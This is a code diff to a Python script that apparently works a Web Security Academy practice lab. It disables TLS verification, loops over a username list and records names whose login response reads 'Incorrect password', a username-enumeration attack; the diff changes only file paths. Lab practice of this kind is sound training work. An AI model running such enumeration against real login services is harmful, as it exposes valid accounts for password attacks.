@@ -1,7 +1,7 @@
 import urllib.request, ssl, re, http.cookiejar, urllib.parse, json, sys
 ctx = ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
 url = 'https://0a6f0052049513ca81605cba006900e4.web-security-academy.net/'
-lists = json.load(open(r'C:/Users/akunp/.cursor/projects/empty-window/trenches-playbook-bot/data/authtest_lists.json'))
+lists = json.load(open(r'D:/bots/trenches-playbook-bot/data/authtest_lists.json'))
 users = lists['users']
 start = int(sys.argv[1]) if len(sys.argv) > 1 else 0
 batch = int(sys.argv[2]) if len(sys.argv) > 2 else 100
@@ -20,5 +20,5 @@ for u in users[start:start+batch]:
     if 'Incorrect password' in msg:
         diff.append(u)
         print("FOUND:", u, "→", msg)
-json.dump(diff, open(r'C:/Users/akunp/.cursor/projects/empty-window/trenches-playbook-bot/data/authenum_diff_' + str(start) + '.json', 'w'))
+json.dump(diff, open(r'D:/bots/trenches-playbook-bot/data/authenum_diff_' + str(start) + '.json', 'w'))
 print("done", start)
